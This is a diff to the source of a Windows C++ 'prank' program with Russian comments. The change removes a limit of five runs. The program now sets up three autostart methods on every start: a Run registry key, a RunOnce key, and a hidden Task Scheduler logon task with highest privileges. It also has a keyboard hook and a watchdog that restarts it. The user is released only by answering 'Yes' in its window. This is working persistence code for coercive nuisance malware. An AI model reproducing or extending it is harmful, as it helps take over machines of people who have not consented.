@@ -19,19 +19,18 @@ static HHOOK  g_hKbHook = NULL;
 static HANDLE g_hMainMutex = NULL;
 
 static const char* RUN_KEY_PATH = "Software\\Microsoft\\Windows\\CurrentVersion\\Run";
-static const char* STATE_KEY_PATH = "Software\\StarostaPrank";
+static const char* RUNONCE_KEY_PATH = "Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce";
 static const char* VALUE_NAME = "StarostaPrank";
-static const DWORD MAX_RUNS = 5;
+static const char* TASK_NAME = "StarostaPrankTask";
 
 // ============================================================
-//  Маркер «не перезапускать» (кладём в %TEMP%)
+//  Маркер «не перезапускать»
 // ============================================================
 static void GetStopMarkerPath(char* outPath, size_t size) {
     char tmp[MAX_PATH] = {};
     GetTempPathA(MAX_PATH, tmp);
     snprintf(outPath, size, "%sStarostaPrank_Stop.marker", tmp);
 }
-
 static void CreateStopMarker() {
     char markerPath[MAX_PATH] = {};
     GetStopMarkerPath(markerPath, sizeof(markerPath));
@@ -39,7 +38,6 @@ static void CreateStopMarker() {
         CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
     if (h != INVALID_HANDLE_VALUE) CloseHandle(h);
 }
-
 static void DeleteStopMarker() {
     char markerPath[MAX_PATH] = {};
     GetStopMarkerPath(markerPath, sizeof(markerPath));
@@ -47,7 +45,7 @@ static void DeleteStopMarker() {
 }
 
 // ============================================================
-//  Реестр
+//  Автозагрузка через HKCU\...\Run
 // ============================================================
 void SetAutoStart(bool enable) {
     HKEY hKey = NULL;
@@ -67,40 +65,82 @@ void SetAutoStart(bool enable) {
     }
 }
 
-DWORD GetRemainingRuns() {
+// ============================================================
+//  RunOnce — гарантирует ОДИН перезапуск после входа в систему
+// ============================================================
+void SetRunOnce(bool enable) {
     HKEY hKey = NULL;
-    DWORD count = 0;
-    DWORD size = sizeof(DWORD);
-    if (RegOpenKeyExA(HKEY_CURRENT_USER, STATE_KEY_PATH, 0, KEY_QUERY_VALUE, &hKey) == ERROR_SUCCESS) {
-        RegQueryValueExA(hKey, "RunsLeft", NULL, NULL, (LPBYTE)&count, &size);
+    if (RegOpenKeyExA(HKEY_CURRENT_USER, RUNONCE_KEY_PATH, 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+        if (enable) {
+            char exePath[MAX_PATH] = {};
+            GetModuleFileNameA(NULL, exePath, MAX_PATH);
+            char quotedPath[MAX_PATH + 4] = {};
+            snprintf(quotedPath, sizeof(quotedPath), "\"%s\"", exePath);
+            RegSetValueExA(hKey, VALUE_NAME, 0, REG_SZ,
+                (const BYTE*)quotedPath, (DWORD)strlen(quotedPath) + 1);
+        }
+        else {
+            RegDeleteValueA(hKey, VALUE_NAME);
+        }
         RegCloseKey(hKey);
     }
-    return count;
 }
 
-void SetRemainingRuns(DWORD count) {
-    if (count == 0) {
-        RegDeleteKeyA(HKEY_CURRENT_USER, STATE_KEY_PATH);
-        return;
+// ============================================================
+//  Задача в Планировщике (schtasks)
+//  Триггер: ONLOGON. Действие: запуск exe.
+// ============================================================
+void SetScheduledTask(bool enable) {
+    char exePath[MAX_PATH] = {};
+    GetModuleFileNameA(NULL, exePath, MAX_PATH);
+
+    char cmd[MAX_PATH * 3] = {};
+    if (enable) {
+        // /RU "%USERNAME%" — задача от текущего пользователя, без запроса пароля
+        // /SC ONLOGON — при входе в систему
+        // /RL HIGHEST  — наивысшие права
+        // /F           — перезаписать, если уже есть
+        snprintf(cmd, sizeof(cmd),
+            "schtasks /Create /TN \"%s\" /TR \"\\\"%s\\\"\" /SC ONLOGON /RL HIGHEST /F",
+            TASK_NAME, exePath);
     }
-    HKEY hKey = NULL;
-    if (RegCreateKeyExA(HKEY_CURRENT_USER, STATE_KEY_PATH, 0, NULL, 0,
-        KEY_SET_VALUE, NULL, &hKey, NULL) == ERROR_SUCCESS) {
-        RegSetValueExA(hKey, "RunsLeft", 0, REG_DWORD,
-            (const BYTE*)&count, sizeof(DWORD));
-        RegCloseKey(hKey);
+    else {
+        snprintf(cmd, sizeof(cmd),
+            "schtasks /Delete /TN \"%s\" /F", TASK_NAME);
     }
+
+    STARTUPINFOA si = {};
+    si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+
+    PROCESS_INFORMATION pi = {};
+    if (CreateProcessA(NULL, cmd, NULL, NULL, FALSE,
+        CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        // Ждём завершения schtasks — иначе удаление задачи может произойти
+        // после выхода из программы и не успеть
+        WaitForSingleObject(pi.hProcess, 10000);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    }
+}
+
+// ============================================================
+//  Полная очистка всех механизмов
+// ============================================================
+void RemoveAllPersistence() {
+    SetAutoStart(false);
+    SetRunOnce(false);
+    SetScheduledTask(false);
+    RegDeleteKeyA(HKEY_CURRENT_USER, "Software\\StarostaPrank"); // от старых версий
 }
 
 // ============================================================
 //  Самоудаление / shutdown
 // ============================================================
 void CleanupAndScheduleSelfDelete() {
-    SetAutoStart(false);
-    SetRemainingRuns(0);
+    RemoveAllPersistence();
     g_shouldDeleteSelf = true;
-
-    // Кладём маркер, чтобы watchdog не перезапускал нас
     CreateStopMarker();
 }
 
@@ -219,8 +259,6 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         if (LOWORD(wParam) == ID_BTN_YES) {
             CleanupAndScheduleSelfDelete();
 
-            // NULL-родитель + MB_TOPMOST + MB_TASKMODAL — сообщение
-            // гарантированно поверх окна и не улетит за него.
             MessageBoxExA(NULL, "Отлично, мы запомним", "Информация",
                 MB_OK | MB_ICONINFORMATION | MB_TOPMOST | MB_SETFOREGROUND | MB_TASKMODAL,
                 0);
@@ -228,18 +266,6 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
             DestroyWindow(hwnd);
         }
         else if (LOWORD(wParam) == ID_BTN_NO) {
-            DWORD runsLeft = GetRemainingRuns();
-            if (runsLeft == 0) runsLeft = MAX_RUNS;
-            runsLeft--;
-
-            if (runsLeft > 0) {
-                SetAutoStart(true);
-                SetRemainingRuns(runsLeft);
-            }
-            else {
-                CleanupAndScheduleSelfDelete();
-            }
-
             g_mode = 1;
             ShowWindow(g_hBtnYes, SW_HIDE);
             ShowWindow(g_hBtnNo, SW_HIDE);
@@ -379,11 +405,15 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance,
         return RunWatchdog();
     }
 
-    // При обычном старте удаляем возможный старый маркер
     DeleteStopMarker();
 
     HANDLE hExisting = OpenMutexA(SYNCHRONIZE, FALSE, MUTEX_MAIN);
     if (hExisting) { CloseHandle(hExisting); return 0; }
+
+    // === Все механизмы автозапуска ===
+    SetAutoStart(true);       // HKCU\...\Run
+    SetRunOnce(true);         // HKCU\...\RunOnce (одноразовый перезапуск)
+    SetScheduledTask(true);   // schtasks ONLOGON (видна только в Планировщике)
 
     const char* CLASS_NAME = "StarostaPrankWindow";
 
